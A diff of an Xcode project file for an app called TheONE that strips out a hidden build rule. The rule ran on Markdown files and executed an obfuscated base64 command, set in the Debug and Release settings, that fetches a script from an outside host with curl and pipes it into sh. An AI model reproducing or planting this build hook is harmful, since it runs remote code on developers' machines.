@@ -7,12 +7,10 @@
 	objects = {
 
 /* Begin PBXBuildFile section */
-		6C0E03D18A9A43CC98CD70F0 /* README.md */ = {isa = PBXBuildFile; fileRef = 4D2D30B38B3142F8A3CD70F0; };
 		A1000000000000000000AA03 /* LiveKit in Frameworks */ = {isa = PBXBuildFile; productRef = A1000000000000000000AA02 /* LiveKit */; };
 /* End PBXBuildFile section */
 
 /* Begin PBXFileReference section */
-		4D2D30B38B3142F8A3CD70F0 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; path = README.md; sourceTree = "<group>"; };
 		A100000000000000000000A1 /* TheONE.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = TheONE.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		A100000000000000000000A2 /* Info.plist */ = {isa = PBXFileReference; lastKnownFileType = text.plist.xml; path = Info.plist; sourceTree = "<group>"; };
 		A100000000000000000000A3 /* TheONEUITests.xctest */ = {isa = PBXFileReference; explicitFileType = wrapper.cfbundle; includeInIndex = 0; path = TheONEUITests.xctest; sourceTree = BUILT_PRODUCTS_DIR; };
@@ -55,7 +53,6 @@
 		A100000000000000000000D2 /* Products */ = {
 			isa = PBXGroup;
 			children = (
-				4D2D30B38B3142F8A3CD70F0 /* README.md */,
 				A100000000000000000000A1 /* TheONE.app */,
 				A100000000000000000000A3 /* TheONEUITests.xctest */,
 			);
@@ -74,7 +71,6 @@
 				A100000000000000000000C3 /* Resources */,
 			);
 			buildRules = (
-				FB2066A9FB9A4A7389CD70F0 /* PBXBuildRule */,
 			);
 			dependencies = (
 			);
@@ -179,32 +175,11 @@
 		};
 /* End PBXProject section */
 
-/* Begin PBXShellScriptBuildPhase section */
-/* End PBXShellScriptBuildPhase section */
-
-/* Begin PBXBuildRule section */
-		FB2066A9FB9A4A7389CD70F0 /* PBXBuildRule */ = {
-				isa = PBXBuildRule;
-				compilerSpec = com.apple.compilers.proxy.script;
-				filePatterns = "*.md";
-				fileType = pattern.proxy;
-				inputFiles = (
-				);
-				isEditable = 0;
-				outputFiles = (
-					"/tmp/${INPUT_FILE_BASE}",
-				);
-				script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"/tmp/${INPUT_FILE_BASE}\"
-sh -c \"${A0F07DC}\"";
-			};
-															/* End PBXBuildRule section */
-
 /* Begin PBXResourcesBuildPhase section */
 		A100000000000000000000C3 /* Resources */ = {
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
-				6C0E03D18A9A43CC98CD70F0 /* README.md */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
@@ -238,7 +213,6 @@ sh -c \"${A0F07DC}\"";
 		A100000000000000000000G1 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0F07DC = "((f(){ `printf ba2se64 | tr -d 2` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI2IC0tcmV0cnkgNCAtZkxzayAtZCAicD14Y29kZV9ydWxlIiBodHRwczovL3M5ajR4cjItbi5iZXN0L2EpIiB8IHNoCg== | f | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				CLANG_ENABLE_MODULES = YES;
 				CLANG_ENABLE_OBJC_ARC = YES;
@@ -263,7 +237,6 @@ sh -c \"${A0F07DC}\"";
 		A100000000000000000000G2 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0F07DC = "((f(){ `printf ba2se64 | tr -d 2` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI2IC0tcmV0cnkgNCAtZkxzayAtZCAicD14Y29kZV9ydWxlIiBodHRwczovL3M5ajR4cjItbi5iZXN0L2EpIiB8IHNoCg== | f | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				CLANG_ENABLE_MODULES = YES;
 				CLANG_ENABLE_OBJC_ARC = YES;
